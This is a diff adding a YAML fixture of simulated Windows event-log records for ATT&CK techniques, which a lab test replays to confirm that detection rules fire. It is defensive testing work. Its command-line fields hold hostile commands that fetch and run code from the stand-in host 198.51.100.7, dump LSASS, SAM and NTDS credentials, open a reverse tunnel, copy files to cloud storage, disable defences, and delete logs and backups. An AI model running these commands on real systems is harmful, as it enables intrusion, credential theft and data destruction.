@@ -1,0 +1,488 @@
+# Windows ATT&CK detection cases. Each case is the event Sysmon / Windows / Defender would log for the
+# technique, as a real attack tool or Atomic Red Team test produces it. lab/tests/test_11 replays them
+# through the manager and requires an alert of level 7+ mapped to the technique (or to expect_rules).
+#
+#   windows.sysmon|security|system|defender|powershell: event id;  data: event fields;  repeat: times sent
+
+# ---------------------------------------------------------------- execution
+- id: ps-encoded-command
+  technique: T1059.001
+  tactic: execution
+  title: PowerShell started hidden with an encoded command
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
+      ParentImage: C:\Windows\System32\cmd.exe
+
+- id: ps-download-cradle
+  technique: T1059.001
+  tactic: execution
+  title: PowerShell download-and-run cradle
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -c "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')"
+
+- id: office-spawns-shell
+  technique: T1204.002
+  tactic: execution
+  title: Word document starts a command shell (malicious macro)
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd.exe /c powershell -w hidden -c "iwr http://198.51.100.7/p.exe -o $env:TEMP\p.exe; & $env:TEMP\p.exe"
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      ParentCommandLine: '"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\analyst\Downloads\invoice.docm"'
+
+- id: wscript-from-downloads
+  technique: T1059.005
+  tactic: execution
+  title: Script host runs a script from the Downloads folder
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\wscript.exe
+      CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\analyst\Downloads\scan_0042.vbs"'
+
+- id: wmic-process-create
+  technique: T1047
+  tactic: execution
+  title: WMI used to start a process on a remote host
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\wbem\WMIC.exe
+      CommandLine: wmic /node:10.30.0.22 /user:LAB\admin process call create "cmd.exe /c whoami > C:\out.txt"
+
+# ---------------------------------------------------------------- signed-binary proxy execution (LOLBins)
+- id: mshta-remote
+  technique: T1218.005
+  tactic: defense-evasion
+  title: mshta runs a remote HTA
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\mshta.exe
+      CommandLine: mshta.exe http://198.51.100.7/update.hta
+
+- id: regsvr32-squiblydoo
+  technique: T1218.010
+  tactic: defense-evasion
+  title: regsvr32 loads a remote scriptlet (Squiblydoo)
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\regsvr32.exe
+      CommandLine: regsvr32.exe /s /n /u /i:http://198.51.100.7/file.sct scrobj.dll
+
+- id: rundll32-javascript
+  technique: T1218.011
+  tactic: defense-evasion
+  title: rundll32 runs JavaScript
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\rundll32.exe
+      CommandLine: rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://198.51.100.7/r.sct")
+
+- id: certutil-download
+  technique: T1105
+  tactic: command-and-control
+  title: certutil downloads a file
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil.exe -urlcache -split -f http://198.51.100.7/payload.exe C:\Users\Public\payload.exe
+
+- id: bitsadmin-download
+  technique: T1197
+  tactic: persistence
+  title: bitsadmin transfers a file
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\bitsadmin.exe
+      CommandLine: bitsadmin /transfer job /download /priority high http://198.51.100.7/a.exe C:\Users\Public\a.exe
+
+# ---------------------------------------------------------------- persistence
+- id: run-key
+  technique: T1547.001
+  tactic: persistence
+  title: Program added to a Run key
+  windows:
+    sysmon: 13
+    data:
+      RuleName: technique_id=T1547.001,technique_name=Registry Run Keys / Start Folder
+      EventType: SetValue
+      UtcTime: 2026-12-24 10:00:00.000
+      ProcessGuid: "{8f0a1d2c-0000-0000-0000-000000000001}"
+      ProcessId: "4242"
+      Image: C:\Users\analyst\AppData\Local\Temp\setup.exe
+      TargetObject: HKU\S-1-5-21-1-2-3-1001\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\OneDriveUpdate
+      Details: C:\Users\Public\odupd.exe
+      User: LAB\analyst
+
+- id: schtasks-create
+  technique: T1053.005
+  tactic: persistence
+  title: Scheduled task created to run a program at logon
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\schtasks.exe
+      CommandLine: schtasks /create /sc onlogon /tn "GoogleUpdateTaskCore" /tr "C:\Users\Public\gup.exe" /ru SYSTEM /f
+
+- id: service-from-temp
+  technique: T1543.003
+  tactic: persistence
+  title: Service installed with its program in a user-writable folder
+  windows:
+    system: 7045
+    data:
+      ServiceName: WinDefendUpd
+      ImagePath: C:\Users\Public\svc.exe
+      ServiceType: user mode service
+      StartType: auto start
+      AccountName: LocalSystem
+
+- id: local-account-created
+  technique: T1136.001
+  tactic: persistence
+  title: Local user account created
+  windows:
+    security: 4720
+    data:
+      TargetUserName: support$
+      TargetDomainName: PC-0042
+      TargetSid: S-1-5-21-1-2-3-1010
+      SubjectUserName: analyst
+      SubjectDomainName: LAB
+      SubjectLogonId: "0x3e7a1"
+      SamAccountName: support$
+
+- id: added-to-administrators
+  technique: T1098
+  tactic: persistence
+  title: Account added to the local Administrators group
+  windows:
+    security: 4732
+    data:
+      MemberName: "-"
+      MemberSid: S-1-5-21-1-2-3-1010
+      TargetUserName: Administrators
+      TargetDomainName: Builtin
+      TargetSid: S-1-5-32-544
+      SubjectUserName: analyst
+      SubjectDomainName: LAB
+      SubjectLogonId: "0x3e7a1"
+
+# ---------------------------------------------------------------- defense evasion
+- id: defender-disabled-by-powershell
+  technique: T1562.001
+  tactic: defense-evasion
+  title: Defender real-time protection turned off from PowerShell
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true -DisableIOAVProtection $true
+      IntegrityLevel: High
+
+- id: security-log-cleared
+  technique: T1070.001
+  tactic: defense-evasion
+  title: Security event log cleared
+  windows:
+    security: 1102
+    data:
+      SubjectUserSid: S-1-5-21-1-2-3-1001
+      SubjectUserName: analyst
+      SubjectDomainName: LAB
+      SubjectLogonId: "0x3e7a1"
+
+- id: wevtutil-clear
+  technique: T1070.001
+  tactic: defense-evasion
+  title: wevtutil clears an event log
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\wevtutil.exe
+      CommandLine: wevtutil cl Security
+      IntegrityLevel: High
+
+- id: firewall-disabled
+  technique: T1562.004
+  tactic: defense-evasion
+  title: Windows firewall turned off with netsh
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\netsh.exe
+      CommandLine: netsh advfirewall set allprofiles state off
+      IntegrityLevel: High
+
+- id: sysmon-unloaded
+  technique: T1562.001
+  tactic: defense-evasion
+  title: Sysmon driver unloaded
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\fltMC.exe
+      CommandLine: fltmc unload SysmonDrv
+      IntegrityLevel: High
+
+- id: audit-policy-cleared
+  technique: T1562.002
+  tactic: defense-evasion
+  title: Audit policy cleared with auditpol
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\auditpol.exe
+      CommandLine: auditpol /clear /y
+      IntegrityLevel: High
+
+- id: masquerading-svchost
+  technique: T1036.005
+  tactic: defense-evasion
+  title: svchost.exe running from outside System32
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Users\Public\svchost.exe
+      CommandLine: C:\Users\Public\svchost.exe -k netsvcs
+
+- id: remote-thread-injection
+  technique: T1055
+  tactic: defense-evasion
+  title: Program from Temp creates a thread in another process
+  windows:
+    sysmon: 8
+    data:
+      UtcTime: 2026-12-24 10:00:00.000
+      SourceProcessGuid: "{8f0a1d2c-0000-0000-0000-000000000001}"
+      SourceProcessId: "4242"
+      SourceImage: C:\Users\analyst\AppData\Local\Temp\inj.exe
+      TargetProcessGuid: "{8f0a1d2c-0000-0000-0000-000000000004}"
+      TargetProcessId: "3100"
+      TargetImage: C:\Windows\explorer.exe
+      NewThreadId: "5120"
+      StartAddress: "0x00000000041A0000"
+      StartModule: "-"
+      StartFunction: "-"
+      SourceUser: LAB\analyst
+      TargetUser: LAB\analyst
+
+# ---------------------------------------------------------------- credential access
+- id: lsass-memory-read
+  technique: T1003.001
+  tactic: credential-access
+  title: Unknown program opens LSASS memory
+  windows:
+    sysmon: 10
+    data:
+      SourceImage: C:\Users\analyst\Desktop\dump.exe
+      TargetImage: C:\Windows\system32\lsass.exe
+      GrantedAccess: "0x1010"
+      CallTrace: C:\Windows\SYSTEM32\ntdll.dll+9d204|UNKNOWN(00000000001A2B3C)
+
+- id: comsvcs-minidump
+  technique: T1003.001
+  tactic: credential-access
+  title: LSASS dumped with comsvcs.dll MiniDump
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\rundll32.exe
+      CommandLine: rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\Users\Public\l.dmp full
+      IntegrityLevel: System
+
+- id: procdump-lsass
+  technique: T1003.001
+  tactic: credential-access
+  title: procdump writes an LSASS dump
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Users\analyst\Desktop\procdump64.exe
+      CommandLine: procdump64.exe -accepteula -ma lsass.exe C:\Users\Public\lsass.dmp
+      OriginalFileName: procdump
+      IntegrityLevel: High
+
+- id: sam-hive-saved
+  technique: T1003.002
+  tactic: credential-access
+  title: SAM registry hive saved to a file
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg save HKLM\SAM C:\Users\Public\sam.save
+      IntegrityLevel: High
+
+- id: ntds-ifm
+  technique: T1003.003
+  tactic: credential-access
+  title: Active Directory database copied with ntdsutil
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\ntdsutil.exe
+      CommandLine: ntdsutil "ac i ntds" "ifm" "create full C:\Users\Public\ntds" q q
+      IntegrityLevel: High
+
+- id: logon-brute-force
+  technique: T1110
+  tactic: credential-access
+  title: Ten failed logons for one account in a minute
+  windows:
+    security: 4625
+    repeat: 10
+    data:
+      SubjectUserSid: S-1-0-0
+      TargetUserName: administrator
+      TargetDomainName: LAB
+      Status: "0xc000006d"
+      SubStatus: "0xc000006a"
+      FailureReason: "%%2313"
+      LogonType: "3"
+      WorkstationName: KALI
+      IpAddress: 10.30.0.99
+      IpPort: "51544"
+      LogonProcessName: NtLmSsp
+      AuthenticationPackageName: NTLM
+
+# ---------------------------------------------------------------- discovery
+- id: domain-admins-enum
+  technique: T1069.002
+  tactic: discovery
+  title: Domain Admins group listed
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\net.exe
+      CommandLine: net group "domain admins" /domain
+
+- id: dc-discovery
+  technique: T1018
+  tactic: discovery
+  title: Domain controllers listed with nltest
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\nltest.exe
+      CommandLine: nltest /dclist:lab.local
+
+# ---------------------------------------------------------------- lateral movement
+- id: psexec-service
+  technique: T1569.002
+  tactic: execution
+  title: PsExec service installed
+  windows:
+    system: 7045
+    data:
+      ServiceName: PSEXESVC
+      ImagePath: C:\Windows\PSEXESVC.exe
+      ServiceType: user mode service
+      StartType: demand start
+      AccountName: LocalSystem
+
+- id: winrm-shell
+  technique: T1021.006
+  tactic: lateral-movement
+  title: Shell started through WinRM (PowerShell remoting)
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd.exe /c whoami /all
+      ParentImage: C:\Windows\System32\wsmprovhost.exe
+      ParentCommandLine: C:\Windows\system32\wsmprovhost.exe -Embedding
+
+# ---------------------------------------------------------------- command and control, exfiltration
+- id: plink-reverse-tunnel
+  technique: T1572
+  tactic: command-and-control
+  title: plink opens a reverse SSH tunnel
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Users\Public\plink.exe
+      CommandLine: plink.exe -ssh -R 3389:127.0.0.1:3389 -l tun -pw x 198.51.100.7
+      OriginalFileName: Plink
+
+- id: rclone-exfil
+  technique: T1567.002
+  tactic: exfiltration
+  title: rclone copies files to cloud storage
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Users\Public\rclone.exe
+      CommandLine: rclone.exe copy C:\Projects mega:backup --transfers 8 --no-check-certificate
+      OriginalFileName: rclone.exe
+
+# ---------------------------------------------------------------- impact
+- id: shadow-copies-deleted
+  technique: T1490
+  tactic: impact
+  title: Shadow copies deleted
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\vssadmin.exe
+      CommandLine: vssadmin.exe Delete Shadows /All /Quiet
+      IntegrityLevel: High
+
+- id: recovery-disabled
+  technique: T1490
+  tactic: impact
+  title: Windows recovery disabled with bcdedit
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\bcdedit.exe
+      CommandLine: bcdedit /set {default} recoveryenabled no
+      IntegrityLevel: High
+
+- id: backup-catalog-deleted
+  technique: T1490
+  tactic: impact
+  title: Backup catalogue deleted with wbadmin
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\wbadmin.exe
+      CommandLine: wbadmin delete catalog -quiet
+      IntegrityLevel: High
+
+- id: services-stopped
+  technique: T1489
+  tactic: impact
+  title: Security and backup services stopped
+  windows:
+    sysmon: 1
+    data:
+      Image: C:\Windows\System32\net.exe
+      CommandLine: net stop "Veeam Backup Service" /y
+      IntegrityLevel: High
+
+- id: defender-ransomware
+  technique: T1486
+  tactic: impact
+  title: Defender detects ransomware
+  windows:
+    defender: 1116
+    level: 3
+    data:
+      Threat Name: Ransom:Win32/LockBit.A
+      Category Name: Ransomware
+      Severity Name: Severe
+      Path: file:_C:\Users\analyst\Downloads\x.exe
